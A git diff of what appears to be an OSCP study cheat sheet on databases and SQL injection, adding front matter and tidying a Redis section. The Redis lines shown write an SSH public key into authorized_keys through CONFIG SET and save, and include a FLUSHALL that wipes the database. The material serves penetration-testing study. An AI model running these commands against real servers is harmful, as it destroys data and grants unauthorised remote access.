@@ -1,3 +1,8 @@
+---
+title: "Databases and SQL injection"
+tags: [oscp, reference]
+---
+
 # Databases and SQL injection
 
 [Practice methodology](../../README.md#practice-exam-workflow) · [Reference index](00-Reference-Index.md)
@@ -95,9 +100,9 @@ echo "FLUSHALL" | redis-cli -h <RHOST>                                    # clea
 (echo -e "\n\n"; cat ~/.ssh/id_rsa.pub; echo -e "\n\n") > /tmp/key.txt    # wrap SSH public key with newlines
 cat /tmp/key.txt | redis-cli -h <RHOST> -x set s-key                      # store SSH public key in Redis
 redis-cli -h <RHOST>                                                      # reconnect to Redis for config writes
-> CONFIG SET dir /var/lib/redis/.ssh                                      # set Redis write directory to SSH folder
-> CONFIG SET dbfilename authorized_keys                                   # write database as authorized_keys
-> save                                                                    # force Redis to write file
+CONFIG SET dir /var/lib/redis/.ssh                                        # set Redis write directory to SSH folder
+CONFIG SET dbfilename authorized_keys                                     # write database as authorized_keys
+save                                                                      # force Redis to write file
 ```
 
 ## sqlite3
